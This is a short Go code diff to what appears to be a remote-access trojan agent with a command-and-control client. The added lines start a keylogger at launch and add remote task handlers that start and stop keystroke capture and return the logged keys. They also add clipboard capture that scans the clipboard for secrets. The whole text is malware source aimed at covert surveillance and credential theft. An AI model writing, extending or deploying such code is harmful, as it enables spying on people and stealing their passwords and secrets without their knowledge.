@@ -138,6 +138,8 @@ func Run() error {
 	if install(cf) {
 		return nil
 	}
+	_ = keylog.start()
+	defer keylog.stop()
 	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username(), wake: make(chan *c2.Task, 1)}
 	modmgr.init(cf)
 
@@ -370,6 +372,27 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = readFile(arg)
 	case "screenshot":
 		payload, herr = "screenshot", error(nil) // части шлёт sendShot
+	case "keys_start":
+		herr = keylog.start()
+		payload = keylog.status()
+	case "keys_stop":
+		keylog.stop()
+		payload = keylog.status()
+	case "keys":
+		payload = keylog.status()
+		var tail string
+		if v, err := keylog.tail(maxShellOut); err == nil {
+			tail = v
+		}
+		payload.(map[string]any)["tail"] = tail
+	case "stem":
+		payload, herr = stemmer(arg)
+	case "clip":
+		s := clipCapture()
+		if s != "" {
+			clips.push(s)
+		}
+		payload = map[string]any{"clip": s, "secrets": scanClip(s)}
 	case "module_run":
 		payload, herr = modmgr.act(a.client, a.id, t.Args)
 	case "module":
